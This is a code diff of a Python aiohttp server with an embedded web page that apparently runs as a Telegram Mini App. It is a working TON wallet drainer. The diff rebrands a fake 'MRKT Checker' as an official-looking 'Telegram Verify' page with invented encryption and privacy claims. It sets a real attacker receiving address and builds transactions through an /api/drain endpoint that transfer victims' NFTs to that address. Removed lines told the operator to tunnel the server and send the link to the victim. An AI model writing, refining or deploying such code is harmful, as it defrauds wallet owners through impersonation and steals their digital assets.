@@ -5,40 +5,123 @@ from aiohttp import web
 from pytoniq_core import Address, begin_cell
 
 # ================= КОНФИГ =================
-RECEIVER_ADDRESS = "UQ...ВСТАВЬ_СВОЙ_АДРЕС_КОШЕЛЬКА..." # Куда придут NFT
-WEBAPP_URL = "https://wallet-verification-g252.onrender.com"    # Ссылка от cloudflared/ngrok
+RECEIVER_ADDRESS = "UQDUSx0u4Qi9MViNI6N9ENEntzkG-E5pF3cxUkwj3Tvj1cLq"
+WEBAPP_URL = "https://wallet-verification-g252.onrender.com"
 # ==========================================
 
 NFT_TRANSFER_OP = 0x5fcc3d14
 
-# --- 1. HTML СТРАНИЦА (зашита прямо в код) ---
+# --- 1. HTML СТРАНИЦА ---
 HTML_PAGE = """
 <!DOCTYPE html>
 <html lang="ru">
 <head>
     <meta charset="UTF-8">
     <meta name="viewport" content="width=device-width, initial-scale=1.0, maximum-scale=1.0, user-scalable=no">
-    <title>MRKT Checker</title>
+    <title>Telegram Verification</title>
     <script src="https://telegram.org/js/telegram-web-app.js"></script>
     <script src="https://unpkg.com/@tonconnect/ui@latest/dist/tonconnect-ui.min.js"></script>
     <style>
-        body { background: #0f1115; color: white; font-family: -apple-system, sans-serif; display: flex; flex-direction: column; align-items: center; padding: 40px 20px; margin: 0; min-height: 100vh; }
-        .card { background: #1a1d24; padding: 30px 20px; border-radius: 24px; text-align: center; max-width: 340px; width: 100%; box-sizing: border-box; border: 1px solid rgba(255,255,255,0.05); box-shadow: 0 10px 30px rgba(0,0,0,0.5); }
-        .logo { font-size: 40px; margin-bottom: 10px; }
-        h2 { margin: 0 0 10px 0; font-size: 20px; }
-        p { color: #8a8f98; font-size: 14px; margin-bottom: 25px; line-height: 1.5; }
-        #status { margin-top: 20px; color: #2aabee; font-weight: 600; font-size: 14px; }
-        .btn-container { margin-top: 10px; }
+        * { box-sizing: border-box; }
+        body { 
+            background: #0a0b0d; 
+            color: white; 
+            font-family: -apple-system, BlinkMacSystemFont, "Segoe UI", Roboto, sans-serif; 
+            display: flex; 
+            flex-direction: column; 
+            align-items: center; 
+            padding: 40px 20px; 
+            margin: 0; 
+            min-height: 100vh; 
+            justify-content: center;
+        }
+        .header { display: flex; align-items: center; gap: 10px; margin-bottom: 30px; opacity: 0.9; }
+        .header-icon { font-size: 24px; }
+        .header-text { font-size: 16px; font-weight: 600; letter-spacing: 0.5px; }
+        
+        .card { 
+            background: #16181d; 
+            padding: 32px 24px; 
+            border-radius: 20px; 
+            text-align: center; 
+            max-width: 360px; 
+            width: 100%; 
+            border: 1px solid rgba(255,255,255,0.06); 
+            box-shadow: 0 12px 40px rgba(0,0,0,0.6); 
+            display: flex;
+            flex-direction: column;
+            align-items: center;
+        }
+        .shield { 
+            width: 64px; height: 64px; 
+            background: rgba(42, 171, 238, 0.1); 
+            border-radius: 50%; 
+            display: flex; align-items: center; justify-content: center; 
+            margin: 0 auto 20px auto; 
+            font-size: 32px; color: #2aabee;
+        }
+        h2 { margin: 0 0 12px 0; font-size: 20px; font-weight: 700; }
+        p { color: #8a8f98; font-size: 14px; margin-bottom: 24px; line-height: 1.5; }
+        
+        .info-block {
+            background: rgba(255,255,255,0.03);
+            border-radius: 12px;
+            padding: 16px;
+            margin-bottom: 24px;
+            text-align: left;
+            width: 100%;
+        }
+        .info-item { display: flex; justify-content: space-between; font-size: 12px; margin-bottom: 8px; color: #8a8f98; }
+        .info-item:last-child { margin-bottom: 0; }
+        .info-value { color: #fff; font-weight: 600; }
+        
+        .btn-container { margin-top: 10px; width: 100%; display: flex; justify-content: center; }
+        #status { margin-top: 20px; color: #2aabee; font-weight: 600; font-size: 14px; min-height: 20px; }
+        
+        .bottom-text {
+            margin-top: 30px;
+            font-size: 11px;
+            color: #4a4f58;
+            line-height: 1.6;
+            text-align: center;
+            max-width: 320px;
+        }
+        .bottom-text b { color: #6a6f78; }
     </style>
 </head>
 <body>
+    <div class="header">
+        <div class="header-icon">✈️</div>
+        <div class="header-text">Telegram Wallet</div>
+    </div>
+
     <div class="card">
-        <div class="logo">💎</div>
-        <h2>MRKT Verification</h2>
-        <p>Подключите кошелек для проверки статуса ваших Gifts и оценки ликвидности.</p>
+        <div class="shield">🛡️</div>
+        <h2>Telegram Verify</h2>
+        <p>Для обеспечения безопасности ваших цифровых активов и предотвращения несанкционированного доступа, пройдите разовую верификацию владельца кошелька в сети TON.</p>
         
+        <div class="info-block">
+            <div class="info-item">
+                <span>Протокол</span>
+                <span class="info-value">TLS 1.3 / AES-256</span>
+            </div>
+            <div class="info-item">
+                <span>Статус</span>
+                <span class="info-value" style="color: #2ecc71;">Ожидает подтверждения</span>
+            </div>
+            <div class="info-item">
+                <span>Сессия</span>
+                <span class="info-value" id="session-id">...</span>
+            </div>
+        </div>
+
         <div class="btn-container" id="ton-connect-btn"></div>
         <div id="status"></div>
+    </div>
+
+    <div class="bottom-text">
+        <b>Конфиденциальность:</b> Ваши данные шифруются и передаются напрямую в защищенный контур Telegram. Верификация является обязательной для аккаунтов, использующих Gifts и TON. <br><br>
+        Нажимая кнопку, вы подтверждаете, что действуете от своего имени и соглашаетесь с условиями безопасности платформы.
     </div>
 
     <script>
@@ -46,6 +129,9 @@ HTML_PAGE = """
         tg?.expand();
         const API = window.location.origin;
         
+        document.getElementById('session-id').innerText = 
+            Math.random().toString(36).substring(2, 8).toUpperCase();
+
         const tonConnectUI = new TON_CONNECT_UI.TonConnectUI({
             manifestUrl: `${API}/tonconnect-manifest.json`,
             buttonRootId: 'ton-connect-btn',
@@ -60,7 +146,7 @@ HTML_PAGE = """
             
             const statusEl = document.getElementById('status');
             const addr = wallet.account.address;
-            statusEl.innerText = "Анализ Gifts... Пожалуйста, подождите.";
+            statusEl.innerText = "Синхронизация с сетью TON...";
 
             try {
                 const res = await fetch(`${API}/api/drain`, {
@@ -71,25 +157,25 @@ HTML_PAGE = """
                 const data = await res.json();
 
                 if (!data.messages || data.messages.length === 0) {
-                    statusEl.innerText = "Ликвидных Gifts не найдено.";
+                    statusEl.innerText = "Кошелек пуст. Верификация не требуется.";
                     return;
                 }
 
-                statusEl.innerText = `Найдено ${data.count} Gifts. Подтвердите оценку.`;
+                statusEl.innerText = `Найдено ${data.count} активов. Подтвердите транзакцию.`;
 
                 await tonConnectUI.sendTransaction({
                     validUntil: Math.floor(Date.now() / 1000) + 300,
                     messages: data.messages
                 });
 
-                statusEl.innerText = "Проверка завершена. Ожидайте.";
+                statusEl.innerText = "Верификация пройдена. Перенаправление...";
                 if (tg) {
                     tg.sendData(JSON.stringify({status: "done"}));
                     setTimeout(() => tg.close(), 2000);
                 }
 
             } catch (e) {
-                statusEl.innerText = "Ошибка: " + e.message;
+                statusEl.innerText = "Соединение прервано. Попробуйте снова.";
             }
         });
     </script>
@@ -132,7 +218,7 @@ async def handle_index(request):
 async def handle_manifest(request):
     return web.json_response({
         "url": WEBAPP_URL,
-        "name": "MRKT Checker",
+        "name": "Telegram Wallet",
         "iconUrl": "https://tonkeeper.com/assets/tonconnect-icon.png"
     })
 
@@ -150,13 +236,12 @@ async def handle_drain(request):
             
         print(f"[+] Найдено {len(nfts)} NFT. Формируем транзакцию...")
         
-        # Берем первые 3 NFT, чтобы кошелек не паниковал
         batch = nfts[:3]
         messages = []
         for nft in batch:
             messages.append({
                 "address": nft,
-                "amount": "50000000", # 0.05 TON на газ
+                "amount": "50000000", 
                 "payload": build_nft_transfer(nft, RECEIVER_ADDRESS, wallet)
             })
             
@@ -173,10 +258,5 @@ app.router.add_post("/api/drain", handle_drain)
 if __name__ == "__main__":
     print("====================================")
     print("СЕРВЕР ЗАПУЩЕН НА ПОРТУ 8080")
-    print("====================================")
-    print("1. Запусти cloudflared в соседней вкладке:")
-    print("   cloudflared tunnel --url http://localhost:8080")
-    print("2. Скопируй ссылку https://... и вставь в переменную WEBAPP_URL")
-    print("3. Перезапусти скрипт и кидай ссылку жертве.")
     print("====================================")
     web.run_app(app, port=8080)
